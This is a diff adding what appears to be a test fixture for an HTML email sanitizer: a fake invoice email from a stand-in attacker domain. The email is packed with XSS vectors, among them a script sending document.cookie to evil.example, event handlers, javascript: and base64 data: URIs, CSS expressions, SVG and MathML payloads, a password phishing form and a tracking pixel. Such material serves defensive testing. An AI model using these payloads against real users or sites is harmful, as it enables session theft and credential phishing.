@@ -1,0 +1,21 @@
+From: attacker@evil.example
+To: me@example.com
+Subject: Totally legit invoice
+Date: Tue, 03 Dec 2024 07:00:00 +0000
+Message-ID: <evil-1@evil.example>
+Content-Type: text/html; charset=utf-8
+
+<html onload="x()"><head><base href="http://evil.example/"><meta http-equiv="refresh" content="0;url=http://evil.example"><link rel="stylesheet" href="http://evil.example/x.css"></head>
+<body onload="steal()"><script>fetch('http://evil.example/'+document.cookie)</script>
+<iframe src="http://evil.example/frame"></iframe><embed src="x.swf"><object data="x"></object>
+<form action="http://evil.example/post"><input name="pw" type="password"><button>Pay</button></form>
+<a href="javascript:alert(document.domain)" onclick="steal()">Pay now</a>
+<a href="  jAvAsCrIpT:alert(1)">obfuscated</a><a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">data</a>
+<img src="x" onerror="steal()"><img src="javascript:alert(1)">
+<div style="background:url(javascript:alert(1));width:expression(alert(1));position:fixed;top:0;left:0">overlay</div>
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><script>alert(1)</script></svg>
+<math><mi xlink:href="javascript:alert(1)">x</mi></math>
+<p>Invoice total: $1,000</p>
+<!--[if mso]><script>alert(1)</script><![endif]-->
+<noscript><img src="http://evil.example/np.gif"></noscript>
+</body></html>
